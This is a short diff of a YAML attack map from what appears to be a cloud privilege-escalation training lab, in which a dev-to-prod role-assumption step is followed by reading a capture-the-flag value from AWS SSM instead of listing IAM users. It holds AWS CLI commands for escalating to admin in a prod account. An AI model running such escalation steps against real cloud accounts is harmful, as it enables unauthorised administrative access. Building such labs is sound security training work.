@@ -54,7 +54,7 @@ attackMap:
       command: aws sts assume-role --role-arn arn:aws:iam::{prod_account_id}:role/pl-prod-xsare-to-admin-target-role --role-session-name
         xsare-attack-session
     - description: Verify administrative access in the prod account
-      command: aws iam list-users --max-items 1
+      command: aws ssm get-parameter --name /pathfinding-labs/flags/dev-to-prod-simple-role-assumption-to-admin --query 'Parameter.Value' --output text
   - from: target-role
     to: ctf-flag
     label: ssm:GetParameter
